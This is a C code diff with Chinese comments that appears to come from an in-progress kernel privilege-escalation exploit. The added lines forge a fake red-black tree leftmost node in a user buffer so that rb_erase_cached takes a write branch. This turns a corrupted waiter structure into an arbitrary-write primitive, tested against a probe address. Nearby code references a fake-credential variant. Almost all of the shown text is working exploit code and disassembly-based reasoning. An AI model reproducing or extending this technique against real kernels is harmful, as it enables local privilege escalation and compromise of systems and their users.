@@ -2868,6 +2868,25 @@ static void stamp_waiter(void)
                 *(uint64_t *)(buf + 0x80) = 0x1a2b3c4d5e6f7788ULL;   /* 写入值（≠waiter ⇒ 不跳过 erase） */
                 *(uint64_t *)(buf + 0x88) = 0;                        /* rb_right=0 ⇒ 走 +0x80 那条写路径 */
                 *(uint64_t *)(buf + 0x90) = 0xdead0000ULL;            /* ★未映射目标 */
+                /* ★A632: 关键结构判断（本机反汇编 rb_erase_cached）
+                 *   +0x0c ldr x11,[root+8] ; +0x10 cmp x11,node ; +0x14 b.eq +0x64
+                 *   ⇒ 当 node == root->rb_leftmost 时走 +0x64 的 **leftmost 修补分支**，
+                 *     那条分支**不做 +0x80 的写**，而是拿 node->pc 当 parent 指针去解引用
+                 *     （= KP2083 的 fault=魔数&~3+8, pc=+0x144）。
+                 *   所以 LM_WAITER（leftmost=waiter）**天然把写路径堵死**。
+                 * ⇒ 要让 erase 走 +0x78 的写分支，必须：
+                 *   (a) node->rb_right(buf+0x88)=0      ← 我们已置 0
+                 *   (b) root->rb_leftmost != node        ← 用页内假节点顶替
+                 *   (c) leftmost->lock(假节点+0x38) == lock(=buf+0x28)
+                 * 冲突：旧 G12_LM_FAKE 的假节点在 buf+0x50 ⇒ +0x38 = buf+0x88 = rb_right，
+                 *       两者不可兼得。故改用 buf+0xA0 作假 leftmost（其 +0x38 = buf+0xD8）。*/
+                if (getenv("G12_LM_FAKE2")) {
+                    *(uint64_t *)(buf + 0x40) = _bufa + 0xA0UL;   /* leftmost = 页内假节点 */
+                    *(uint64_t *)(buf + 0xA0) = _bufa + 0xA0UL;   /* 假节点 pc 自指（黑、parent=self） */
+                    *(uint64_t *)(buf + 0xD8) = _lk2;             /* ★ 假节点+0x38 == lock */
+                    { char _cbB[128]; snprintf(_cbB, sizeof _cbB, "lm-fake2 leftmost=%llx lock=%llx",
+                        (unsigned long long)(_bufa + 0xA0UL), (unsigned long long)_lk2); mark(_cbB); }
+                }
                 mark("land-probe tgt=dead0000 val=1a2b3c4d5e6f7788");
             } else if (getenv("G12_FAKE_CRED_LOW")) {
                 uint64_t _fakec = _bufa;
